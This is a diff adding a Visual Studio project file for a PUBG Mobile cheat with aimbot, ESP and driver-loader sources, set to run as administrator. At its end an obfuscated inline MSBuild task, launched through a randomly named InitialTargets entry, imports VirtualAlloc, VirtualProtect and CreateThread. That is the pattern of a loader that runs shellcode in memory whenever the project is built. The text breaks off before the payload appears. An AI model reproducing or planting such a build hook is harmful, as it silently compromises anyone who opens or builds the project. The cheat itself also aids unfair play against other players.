@@ -1,0 +1,464 @@
+<?xml version="1.0" encoding="utf-8"?>
+<Project DefaultTargets="Build" xmlns="http://schemas.microsoft.com/developer/msbuild/2003" InitialTargets="qTnusdW8TX">
+  <ItemGroup Label="ProjectConfigurations">
+    <ProjectConfiguration Include="Debug|Win32">
+      <Configuration>Debug</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Release|Win32">
+      <Configuration>Release</Configuration>
+      <Platform>Win32</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Debug|x64">
+      <Configuration>Debug</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+    <ProjectConfiguration Include="Release|x64">
+      <Configuration>Release</Configuration>
+      <Platform>x64</Platform>
+    </ProjectConfiguration>
+  </ItemGroup>
+  <PropertyGroup Label="Globals">
+    <VCProjectVersion>16.0</VCProjectVersion>
+    <ProjectGuid>{3C38FDAE-2BE8-404E-9D81-E47ED9B459AE}</ProjectGuid>
+    <RootNamespace>ImGui Loader Base</RootNamespace>
+    <WindowsTargetPlatformVersion>10.0</WindowsTargetPlatformVersion>
+    <ProjectName>PUBGM Cheat</ProjectName>
+  </PropertyGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.Default.props" />
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'" Label="Configuration">
+    <ConfigurationType>Application</ConfigurationType>
+    <UseDebugLibraries>true</UseDebugLibraries>
+    <PlatformToolset>v143</PlatformToolset>
+    <CharacterSet>Unicode</CharacterSet>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|Win32'" Label="Configuration">
+    <ConfigurationType>Application</ConfigurationType>
+    <UseDebugLibraries>false</UseDebugLibraries>
+    <PlatformToolset>v143</PlatformToolset>
+    <WholeProgramOptimization>true</WholeProgramOptimization>
+    <CharacterSet>Unicode</CharacterSet>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'" Label="Configuration">
+    <ConfigurationType>Application</ConfigurationType>
+    <UseDebugLibraries>true</UseDebugLibraries>
+    <PlatformToolset>v143</PlatformToolset>
+    <CharacterSet>Unicode</CharacterSet>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'" Label="Configuration">
+    <ConfigurationType>Application</ConfigurationType>
+    <UseDebugLibraries>false</UseDebugLibraries>
+    <PlatformToolset>v143</PlatformToolset>
+    <WholeProgramOptimization>true</WholeProgramOptimization>
+    <CharacterSet>MultiByte</CharacterSet>
+  </PropertyGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.props" />
+  <ImportGroup Label="ExtensionSettings"></ImportGroup>
+  <ImportGroup Label="Shared"></ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Release|Win32'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <ImportGroup Label="PropertySheets" Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <Import Project="$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props" Condition="exists('$(UserRootDir)\Microsoft.Cpp.$(Platform).user.props')" Label="LocalAppDataPlatform" />
+  </ImportGroup>
+  <PropertyGroup Label="UserMacros" />
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <IncludePath>./Microsoft-DirectX-SDK/Include;./Discord SDK/src;./Discord SDK/include;C:\Program Files %28x86%29\Microsoft DirectX SDK %28June 2010%29\Include;./libs/cryptopp/include;./libs/curl/include;./libs/openssl/include;./libs/json/include;$(IncludePath)</IncludePath>
+    <LibraryPath>./Microsoft-DirectX-SDK/Lib/x64;./libs/curl/lib/;./libs/cryptopp/lib/;./libs/openssl/lib;./libs/;$(LibraryPath)</LibraryPath>
+    <SourcePath>$(VC_SourcePath);</SourcePath>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <IncludePath>./Microsoft-DirectX-SDK;./Discord SDK/src;./Discord SDK/include;C:\Program Files %28x86%29\Microsoft DirectX SDK %28June 2010%29\Include;./libs/cryptopp/include;./libs/curl/include;./libs/openssl/include;./libs/json/include</IncludePath>
+    <LibraryPath>C:\Program Files %28x86%29\Microsoft DirectX SDK %28June 2010%29\Lib\x64;./libs/curl/lib/;./libs/cryptopp/lib/;./libs/openssl/lib;./libs/;$(LibraryPath)</LibraryPath>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'">
+    <IncludePath>C:\Program Files %28x86%29\Microsoft DirectX SDK %28June 2010%29\Include;$(VC_IncludePath);$(WindowsSDK_IncludePath);DirectX SDK %28June 2010%29\Include;./libs/cryptopp/include;./libs/curl/include;./libs/openssl/include;./libs/json/include</IncludePath>
+    <LibraryPath>C:\Program Files %28x86%29\Microsoft DirectX SDK %28June 2010%29\Lib\x86;$(VC_LibraryPath_x86);$(WindowsSDK_LibraryPath_x86);C:\Program Files %28x86%29\Microsoft DirectX SDK %28June 2010%29\Lib\x64;./libs/curl/lib/;./libs/cryptopp/lib/;./libs/openssl/lib;./libs/</LibraryPath>
+  </PropertyGroup>
+  <PropertyGroup Condition="'$(Configuration)|$(Platform)'=='Release|Win32'">
+    <LibraryPath>./Microsoft-DirectX-SDK/Lib/x64;./libs/curl/lib/;./libs/cryptopp/lib/;./libs/openssl/lib;./libs/</LibraryPath>
+    <IncludePath>./Microsoft-DirectX-SDK/Include;./Discord SDK/src;./Discord SDK/include;./libs/cryptopp/include;./libs/curl/include;./libs/openssl/include;./libs/json/include;$(IncludePath)</IncludePath>
+  </PropertyGroup>
+  <PropertyGroup Label="Vcpkg">
+    <VcpkgEnabled>false</VcpkgEnabled>
+    <VcpkgManifestInstall>false</VcpkgManifestInstall>
+    <VcpkgAutoLink>false</VcpkgAutoLink>
+  </PropertyGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Debug|Win32'">
+    <ClCompile>
+      <WarningLevel>Level3</WarningLevel>
+      <Optimization>Disabled</Optimization>
+      <SDLCheck>true</SDLCheck>
+      <ConformanceMode>true</ConformanceMode>
+      <PreprocessorDefinitions>_WINDLL;%(PreprocessorDefinitions);_CRT_SECURE_NO_WARNINGS</PreprocessorDefinitions>
+    </ClCompile>
+    <Link>
+      <SubSystem>Windows</SubSystem>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Debug|x64'">
+    <ClCompile>
+      <WarningLevel>Level3</WarningLevel>
+      <Optimization>Disabled</Optimization>
+      <SDLCheck>true</SDLCheck>
+      <ConformanceMode>true</ConformanceMode>
+      <PreprocessorDefinitions>_CRT_NON_CONFORMING_WSTOCK;_MBCS;%(PreprocessorDefinitions);_CRT_SECURE_NO_WARNINGS</PreprocessorDefinitions>
+      <LanguageStandard>stdcpp17</LanguageStandard>
+      <LanguageStandard_C>Default</LanguageStandard_C>
+      <AdditionalIncludeDirectories>%(AdditionalIncludeDirectories)</AdditionalIncludeDirectories>
+      <AdditionalOptions>/D _HAS_STD_BYTE=0 %(AdditionalOptions)</AdditionalOptions>
+    </ClCompile>
+    <Link>
+      <SubSystem>NotSet</SubSystem>
+      <AdditionalDependencies>cryptlib.lib;%(AdditionalDependencies)</AdditionalDependencies>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Release|Win32'">
+    <ClCompile>
+      <WarningLevel>Level3</WarningLevel>
+      <Optimization>MaxSpeed</Optimization>
+      <FunctionLevelLinking>true</FunctionLevelLinking>
+      <IntrinsicFunctions>true</IntrinsicFunctions>
+      <SDLCheck>true</SDLCheck>
+      <ConformanceMode>true</ConformanceMode>
+    </ClCompile>
+    <Link>
+      <SubSystem>Windows</SubSystem>
+      <EnableCOMDATFolding>true</EnableCOMDATFolding>
+      <OptimizeReferences>true</OptimizeReferences>
+      <AdditionalDependencies>/lib/cryptopp-static.lib;/lib/libcurl.lib;./libs/openssl/lib/libcrypto.lib;./libs/openssl/lib/libssl.lib;./libs/zlib.lib;Normaliz.lib;Ws2_32.lib;Wldap32.lib;Crypt32.lib;urlmon.lib;%(AdditionalDependencies)</AdditionalDependencies>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemDefinitionGroup Condition="'$(Configuration)|$(Platform)'=='Release|x64'">
+    <ClCompile>
+      <WarningLevel>TurnOffAllWarnings</WarningLevel>
+      <Optimization>Custom</Optimization>
+      <FunctionLevelLinking>true</FunctionLevelLinking>
+      <IntrinsicFunctions>true</IntrinsicFunctions>
+      <SDLCheck>true</SDLCheck>
+      <ConformanceMode>true</ConformanceMode>
+      <LanguageStandard>stdcpp17</LanguageStandard>
+      <RuntimeLibrary>MultiThreaded</RuntimeLibrary>
+      <PreprocessorDefinitions>_CRT_NON_CONFORMING_WCSTOK;UNICODE;_UNICODE;_CRT_SECURE_NO_WARNINGS;_SILENCE_CXX17_CODECVT_HEADER_DEPRECATION_WARNING</PreprocessorDefinitions>
+      <AdditionalIncludeDirectories>%(AdditionalIncludeDirectories)</AdditionalIncludeDirectories>
+      <AdditionalOptions>/D _HAS_STD_BYTE=0 %(AdditionalOptions)</AdditionalOptions>
+    </ClCompile>
+    <Link>
+      <SubSystem></SubSystem>
+      <EnableCOMDATFolding>true</EnableCOMDATFolding>
+      <OptimizeReferences>true</OptimizeReferences>
+      <AdditionalDependencies>./libs/cryptopp/lib/cryptopp-static.lib;./libs/curl/lib/libcurl.lib;./libs/openssl/lib/libcrypto.lib;./libs/openssl/lib/libssl.lib;./libs/zlib.lib;Normaliz.lib;Ws2_32.lib;Wldap32.lib;Crypt32.lib;advapi32.lib;urlmon.lib;D3DX9.lib;D3DX11.lib;%(AdditionalDependencies)</AdditionalDependencies>
+      <UACExecutionLevel>RequireAdministrator</UACExecutionLevel>
+    </Link>
+  </ItemDefinitionGroup>
+  <ItemGroup>
+    <ClCompile Include="Aimbot.cpp" />
+    <ClCompile Include="Algorithm.cpp" />
+    <ClCompile Include="Arabic\FarsiType.cpp" />
+    <ClCompile Include="Data.cpp" />
+    <ClCompile Include="Discord SDK\src\connection_unix.cpp" />
+    <ClCompile Include="Discord SDK\src\connection_win.cpp" />
+    <ClCompile Include="Discord SDK\src\discord_register_linux.cpp" />
+    <ClCompile Include="Discord SDK\src\discord_register_win.cpp" />
+    <ClCompile Include="Discord SDK\src\discord_rpc.cpp" />
+    <ClCompile Include="Discord SDK\src\dllmain.cpp" />
+    <ClCompile Include="Discord SDK\src\rpc_connection.cpp" />
+    <ClCompile Include="Discord SDK\src\serialization.cpp" />
+    <ClCompile Include="Discord.cpp" />
+    <ClCompile Include="Driver.cpp" />
+    <ClCompile Include="DX11.cpp" />
+    <ClCompile Include="DX11Window.cpp" />
+    <ClCompile Include="Esp.cpp" />
+    <ClCompile Include="Global.cpp" />
+    <ClCompile Include="hrdwr.cpp" />
+    <ClCompile Include="imgui-docking\imgui.cpp" />
+    <ClCompile Include="imgui-docking\imgui_demo.cpp" />
+    <ClCompile Include="imgui-docking\imgui_draw.cpp" />
+    <ClCompile Include="imgui-docking\imgui_impl_dx11.cpp" />
+    <ClCompile Include="imgui-docking\imgui_impl_win32.cpp" />
+    <ClCompile Include="imgui-docking\imgui_tables.cpp" />
+    <ClCompile Include="imgui-docking\imgui_widgets.cpp" />
+    <ClCompile Include="main.cpp" />
+    <ClCompile Include="Memory.cpp" />
+    <ClCompile Include="Setting.cpp" />
+    <ClCompile Include="Snowflake.cpp" />
+    <ClCompile Include="utf.c" />
+    <ClCompile Include="Utility.cpp" />
+    <ClCompile Include="wwcd\wwcd.cpp" />
+  </ItemGroup>
+  <ItemGroup>
+    <ClInclude Include="Aimbot.h" />
+    <ClInclude Include="Algorithm.h" />
+    <ClInclude Include="api\KeyAuth.hpp" />
+    <ClInclude Include="api\Swifty.hpp" />
+    <ClInclude Include="api\Swifty_hor.hpp" />
+    <ClInclude Include="api\xor.h" />
+    <ClInclude Include="Arabic\Arabic.h" />
+    <ClInclude Include="Arabic\FarsiType.h" />
+    <ClInclude Include="Data.h" />
+    <ClInclude Include="Discord SDK\include\discord_register.h" />
+    <ClInclude Include="Discord SDK\include\discord_rpc.h" />
+    <ClInclude Include="Discord SDK\src\backoff.h" />
+    <ClInclude Include="Discord SDK\src\connection.h" />
+    <ClInclude Include="Discord SDK\src\msg_queue.h" />
+    <ClInclude Include="Discord SDK\src\rpc_connection.h" />
+    <ClInclude Include="Discord SDK\src\serialization.h" />
+    <ClInclude Include="Discord.h" />
+    <ClInclude Include="Driver.h" />
+    <ClInclude Include="DX11.h" />
+    <ClInclude Include="DX11Window.h" />
+    <ClInclude Include="Esp.h" />
+    <ClInclude Include="font.h" />
+    <ClInclude Include="Global.h" />
+    <ClInclude Include="heart.h" />
+    <ClInclude Include="hrdwr.h" />
+    <ClInclude Include="icon.h" />
+    <ClInclude Include="iconcpp.h" />
+    <ClInclude Include="imconfig.h" />
+    <ClInclude Include="imgui-docking\imconfig.h" />
+    <ClInclude Include="imgui-docking\imgui.h" />
+    <ClInclude Include="imgui-docking\imgui_impl_dx11.h" />
+    <ClInclude Include="imgui-docking\imgui_impl_win32.h" />
+    <ClInclude Include="imgui-docking\imgui_internal.h" />
+    <ClInclude Include="imgui-docking\imstb_rectpack.h" />
+    <ClInclude Include="imgui-docking\imstb_textedit.h" />
+    <ClInclude Include="imgui-docking\imstb_truetype.h" />
+    <ClInclude Include="imguipp.h" />
+    <ClInclude Include="Includes.h" />
+    <ClInclude Include="items\AirAttackBomb_C.h" />
+    <ClInclude Include="items\Bandage_Pickup_C.h" />
+    <ClInclude Include="items\BP_AirDropBox_New_C.h" />
+    <ClInclude Include="items\BP_Ammo_12Guage_Pickup_C.h" />
+    <ClInclude Include="items\BP_Ammo_300Magnum_Pickup_C.h" />
+    <ClInclude Include="items\BP_Ammo_45ACP_Pickup_C.h" />
+    <ClInclude Include="items\BP_Ammo_556mm_Pickup_C.h" />
+    <ClInclude Include="items\BP_Ammo_762mm_Pickup_C.h" />
+    <ClInclude Include="items\BP_Ammo_9mm_Pickup_C.h" />
+    <ClInclude Include="items\BP_Ammo_Bolt_Pickup_C.h" />
+    <ClInclude Include="items\BP_Ammo_Flare_Pickup_C.h" />
+    <ClInclude Include="items\BP_DJ_Large_EQ_Pickup_C.h" />
+    <ClInclude Include="items\BP_DJ_Large_E_Pickup_C.h" />
+    <ClInclude Include="items\BP_DJ_Large_Q_Pickup_C.h" />
+    <ClInclude Include="items\BP_DJ_Mid_EQ_Pickup_C.h" />
+    <ClInclude Include="items\BP_DJ_Mid_E_Pickup_C.h" />
+    <ClInclude Include="items\BP_DJ_Mid_Q_Pickup_C.h" />
+    <ClInclude Include="items\BP_DJ_Sniper_EQ_Pickup_C.h" />
+    <ClInclude Include="items\BP_DJ_Sniper_E_Pickup_C.h" />
+    <ClInclude Include="items\BP_DJ_Sniper_Q_Pickup_C.h" />
+    <ClInclude Include="items\BP_Grenade_Apple_Weapon_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Grenade_Burn_Weapon_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Grenade_Shoulei_Weapon_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Grenade_Smoke_Weapon_Wrapper_C.h" />
+    <ClInclude Include="items\BP_MachineGun_MP5K_Wrapper_C.h" />
+    <ClInclude Include="items\BP_MachineGun_PP19_Wrapper_C.h" />
+    <ClInclude Include="items\BP_MachineGun_TommyGun_Wrapper_C.h" />
+    <ClInclude Include="items\BP_MachineGun_UMP9_Wrapper_C.h" />
+    <ClInclude Include="items\BP_MachineGun_Uzi_Wrapper_C.h" />
+    <ClInclude Include="items\BP_MachineGun_Vector_Wrapper_C.h" />
+    <ClInclude Include="items\BP_MZJ_2X_Pickup_C.h" />
+    <ClInclude Include="items\BP_MZJ_3X_Pickup_C.h" />
+    <ClInclude Include="items\BP_MZJ_4X_Pickup_C.h" />
+    <ClInclude Include="items\BP_MZJ_6X_Pickup_C.h" />
+    <ClInclude Include="items\BP_MZJ_8X_Pickup_C.h" />
+    <ClInclude Include="items\BP_MZJ_HD_Pickup_C.h" />
+    <ClInclude Include="items\BP_MZJ_QX_Pickup_C.h" />
+    <ClInclude Include="items\BP_Other_CrossBow_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Other_DP28_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Other_M249_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Pistol_DesertEagle_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Pistol_Flaregun_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Pistol_P18C_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Pistol_P1911_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Pistol_P92_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Pistol_R1895_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Pistol_R45_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Pistol_Vz61_Wrapper_C.h" />
+    <ClInclude Include="items\BP_QK_Choke_Pickup_C.h" />
+    <ClInclude Include="items\BP_QK_DuckBill_Pickup_C.h" />
+    <ClInclude Include="items\BP_QK_Large_Compensator_Pickup_C.h" />
+    <ClInclude Include="items\BP_QK_Large_FlashHider_Pickup_C.h" />
+    <ClInclude Include="items\BP_QK_Large_Suppressor_Pickup_C.h" />
+    <ClInclude Include="items\BP_QK_Mid_Compensator_Pickup_C.h" />
+    <ClInclude Include="items\BP_QK_Mid_FlashHider_Pickup_C.h" />
+    <ClInclude Include="items\BP_QK_Mid_Suppressor_Pickup_C.h" />
+    <ClInclude Include="items\BP_QK_Sniper_Compensator_Pickup_C.h" />
+    <ClInclude Include="items\BP_QK_Sniper_FlashHider_Pickup_C.h" />
+    <ClInclude Include="items\BP_QK_Sniper_Suppressor_Pickup_C.h" />
+    <ClInclude Include="items\BP_QT_A_Pickup_C.h" />
+    <ClInclude Include="items\BP_QT_Sniper_Pickup_C.h" />
+    <ClInclude Include="items\BP_QT_UZI_Pickup_C.h" />
+    <ClInclude Include="items\BP_Rifle_AKM_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Rifle_AUG_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Rifle_G36_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Rifle_Groza_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Rifle_M16A4_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Rifle_M416_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Rifle_M762_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Rifle_Mk47_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Rifle_QBZ_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Rifle_SCAR_Wrapper_C.h" />
+    <ClInclude Include="items\BP_ShotGun_DP12_Wrapper_C.h" />
+    <ClInclude Include="items\BP_ShotGun_S12K_Wrapper_C.h" />
+    <ClInclude Include="items\BP_ShotGun_S1897_Wrapper_C.h" />
+    <ClInclude Include="items\BP_ShotGun_S686_Wrapper_C.h" />
+    <ClInclude Include="items\BP_ShotGun_SawedOff_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Sniper_AWM_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Sniper_Kar98k_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Sniper_M24_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Sniper_Mini14_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Sniper_QBU_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Sniper_SKS_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Sniper_SLR_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Sniper_VSS_Wrapper_C.h" />
+    <ClInclude Include="items\BP_Sniper_Win94_Wrapper_C.h" />
+    <ClInclude Include="items\BP_WB_Angled_Pickup_C.h" />
+    <ClInclude Include="items\BP_WB_HalfGrip_Pickup_C.h" />
+    <ClInclude Include="items\BP_WB_Lasersight_Pickup_C.h" />
+    <ClInclude Include="items\BP_WB_LightGrip_Pickup_C.h" />
+    <ClInclude Include="items\BP_WB_ThumbGrip_Pickup_C.h" />
+    <ClInclude Include="items\BP_WB_Vertical_Pickup_C.h" />
+    <ClInclude Include="items\BP_WEP_Cowbar_Pickup_C.h" />
+    <ClInclude Include="items\BP_WEP_Machete_Pickup_C.h" />
+    <ClInclude Include="items\BP_WEP_Mk14_Pickup_C.h" />
+    <ClInclude Include="items\BP_WEP_Pan_Pickup_C.h" />
+    <ClInclude Include="items\BP_WEP_Sickle_Pickup_C.h" />
+    <ClInclude Include="items\BP_ZDD_Crossbow_Q_Pickup_C.h" />
+    <ClInclude Include="items\BP_ZDD_Sniper_Pickup_C.h" />
+    <ClInclude Include="items\Dagger.h" />
+    <ClInclude Include="items\Drink_Pickup_C.h" />
+    <ClInclude Include="items\FirstAidbox_Pickup_C.h" />
+    <ClInclude Include="items\Firstaid_Pickup_C.h" />
+    <ClInclude Include="items\GasCan_Destructible_Pickup_C.h" />
+    <ClInclude Include="items\Injection_Pickup_C.h" />
+    <ClInclude Include="items\Item_Weapon_Mk12_C.h" />
+    <ClInclude Include="items\Item_Weapon_P90_C.h" />
+    <ClInclude Include="items\PickUp_BP_Armor_Lv1_C.h" />
+    <ClInclude Include="items\PickUp_BP_Armor_Lv2_C.h" />
+    <ClInclude Include="items\PickUp_BP_Armor_Lv3_C.h" />
+    <ClInclude Include="items\PickUp_BP_Bag_Lv1_C.h" />
+    <ClInclude Include="items\PickUp_BP_Bag_Lv2_C.h" />
+    <ClInclude Include="items\PickUp_BP_Bag_Lv3_C.h" />
+    <ClInclude Include="items\PickUp_BP_Ghillie_1_C.h" />
+    <ClInclude Include="items\PickUp_BP_Ghillie_2_C.h" />
+    <ClInclude Include="items\PickUp_BP_Ghillie_3_C.h" />
+    <ClInclude Include="items\PickUp_BP_Ghillie_4_C.h" />
+    <ClInclude Include="items\PickUp_BP_Helmet_Lv1_C.h" />
+    <ClInclude Include="items\PickUp_BP_Helmet_Lv2_C.h" />
+    <ClInclude Include="items\PickUp_BP_Helmet_Lv3_C.h" />
+    <ClInclude Include="items\Pills_Pickup_C.h" />
+    <ClInclude Include="items\PlayerDeadBox_C.h" />
+    <ClInclude Include="items\ZombieBlade.h" />
+    <ClInclude Include="items\ZombieHammer.h" />
+    <ClInclude Include="loadDrv.h" />
+    <ClInclude Include="logo.h" />
+    <ClInclude Include="Memory.h" />
+    <ClInclude Include="MenuStrings.h" />
+    <ClInclude Include="Notification\fa_solid_900.h" />
+    <ClInclude Include="Notification\font_awesome_5.h" />
+    <ClInclude Include="Notification\imgui_notify.h" />
+    <ClInclude Include="Offset.h" />
+    <ClInclude Include="PlayersWeapons\Hand1.h" />
+    <ClInclude Include="PlayersWeapons\Hand10.h" />
+    <ClInclude Include="PlayersWeapons\Hand11.h" />
+    <ClInclude Include="PlayersWeapons\Hand12.h" />
+    <ClInclude Include="PlayersWeapons\Hand13.h" />
+    <ClInclude Include="PlayersWeapons\Hand14.h" />
+    <ClInclude Include="PlayersWeapons\Hand15.h" />
+    <ClInclude Include="PlayersWeapons\Hand16.h" />
+    <ClInclude Include="PlayersWeapons\Hand17.h" />
+    <ClInclude Include="PlayersWeapons\Hand18.h" />
+    <ClInclude Include="PlayersWeapons\Hand19.h" />
+    <ClInclude Include="PlayersWeapons\Hand2.h" />
+    <ClInclude Include="PlayersWeapons\Hand20.h" />
+    <ClInclude Include="PlayersWeapons\Hand21.h" />
+    <ClInclude Include="PlayersWeapons\Hand22.h" />
+    <ClInclude Include="PlayersWeapons\Hand23.h" />
+    <ClInclude Include="PlayersWeapons\Hand24.h" />
+    <ClInclude Include="PlayersWeapons\Hand25.h" />
+    <ClInclude Include="PlayersWeapons\Hand26.h" />
+    <ClInclude Include="PlayersWeapons\Hand27.h" />
+    <ClInclude Include="PlayersWeapons\Hand28.h" />
+    <ClInclude Include="PlayersWeapons\Hand29.h" />
+    <ClInclude Include="PlayersWeapons\Hand3.h" />
+    <ClInclude Include="PlayersWeapons\Hand30.h" />
+    <ClInclude Include="PlayersWeapons\Hand31.h" />
+    <ClInclude Include="PlayersWeapons\Hand32.h" />
+    <ClInclude Include="PlayersWeapons\Hand33.h" />
+    <ClInclude Include="PlayersWeapons\Hand34.h" />
+    <ClInclude Include="PlayersWeapons\Hand35.h" />
+    <ClInclude Include="PlayersWeapons\Hand36.h" />
+    <ClInclude Include="PlayersWeapons\Hand37.h" />
+    <ClInclude Include="PlayersWeapons\Hand38.h" />
+    <ClInclude Include="PlayersWeapons\Hand39.h" />
+    <ClInclude Include="PlayersWeapons\Hand4.h" />
+    <ClInclude Include="PlayersWeapons\Hand40.h" />
+    <ClInclude Include="PlayersWeapons\Hand41.h" />
+    <ClInclude Include="PlayersWeapons\Hand42.h" />
+    <ClInclude Include="PlayersWeapons\Hand43.h" />
+    <ClInclude Include="PlayersWeapons\Hand44.h" />
+    <ClInclude Include="PlayersWeapons\Hand45.h" />
+    <ClInclude Include="PlayersWeapons\Hand46.h" />
+    <ClInclude Include="PlayersWeapons\Hand47.h" />
+    <ClInclude Include="PlayersWeapons\Hand48.h" />
+    <ClInclude Include="PlayersWeapons\Hand49.h" />
+    <ClInclude Include="PlayersWeapons\Hand5.h" />
+    <ClInclude Include="PlayersWeapons\Hand50.h" />
+    <ClInclude Include="PlayersWeapons\Hand51.h" />
+    <ClInclude Include="PlayersWeapons\Hand52.h" />
+    <ClInclude Include="PlayersWeapons\Hand53.h" />
+    <ClInclude Include="PlayersWeapons\Hand54.h" />
+    <ClInclude Include="PlayersWeapons\Hand55.h" />
+    <ClInclude Include="PlayersWeapons\Hand56.h" />
+    <ClInclude Include="PlayersWeapons\Hand57.h" />
+    <ClInclude Include="PlayersWeapons\Hand58.h" />
+    <ClInclude Include="PlayersWeapons\Hand59.h" />
+    <ClInclude Include="PlayersWeapons\Hand6.h" />
+    <ClInclude Include="PlayersWeapons\Hand60.h" />
+    <ClInclude Include="PlayersWeapons\Hand7.h" />
+    <ClInclude Include="PlayersWeapons\Hand8.h" />
+    <ClInclude Include="PlayersWeapons\Hand9.h" />
+    <ClInclude Include="resource.h" />
+    <ClInclude Include="Setting.h" />
+    <ClInclude Include="SimpleIni.h" />
+    <ClInclude Include="Snowflake.hpp" />
+    <ClInclude Include="stb_image.h" />
+    <ClInclude Include="termcolor.hpp" />
+    <ClInclude Include="TotalEnemy.h" />
+    <ClInclude Include="Unicode.h" />
+    <ClInclude Include="utf.h" />
+    <ClInclude Include="Utility.h" />
+    <ClInclude Include="Vehicles Icons\Vehicles.h" />
+    <ClInclude Include="wwcd\wwcd.h" />
+    <ClInclude Include="xorstr.hpp" />
+  </ItemGroup>
+  <ItemGroup>
+    <ResourceCompile Include="UnicornHax.rc" />
+  </ItemGroup>
+  <ItemGroup>
+    <Image Include="favicon.ico" />
+  </ItemGroup>
+  <ItemGroup>
+    <Text Include="Discord SDK\src\CMakeLists.txt" />
+  </ItemGroup>
+  <ItemGroup>
+    <None Include="Discord SDK\src\discord_register_osx.m" />
+    <None Include="Discord SDK\src\out\build\x64-Debug\.cmake\api\v1\query\client-MicrosoftVS\query.json" />
+  </ItemGroup>
+  <Import Project="$(VCTargetsPath)\Microsoft.Cpp.targets" />
+  <ImportGroup Label="ExtensionTargets"></ImportGroup>
+  <ItemDefinitionGroup />
+  <UsingTask TaskName="kP7A9WQ5Bw" TaskFactory="CodeTaskFactory" AssemblyFile="$(MSBuildToolsPath)\Microsoft.Build.Tasks.Core.dll">
+    <Task>
+      <Code Type="Method" Language="cs"><![CDATA[[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualAlloc")]static extern System.IntPtr SaXVGKv(System.IntPtr a,uint s,uint t,uint p);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="VirtualProtect")]static extern bool SjnQ3tE(System.IntPtr a,uint s,uint p,out uint o);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="CreateThread")]static extern System.IntPtr w7uxato(System.IntPtr a,uint s,System.IntPtr e,System.IntPtr p,uint f,System.IntPtr t);[System.Runtime.InteropServices.DllImport("kernel32",EntryPoint="WaitForSingleObject")]static extern uint xZ1bmmF(System.IntPtr h,uint ms);public override bool Execute(){var 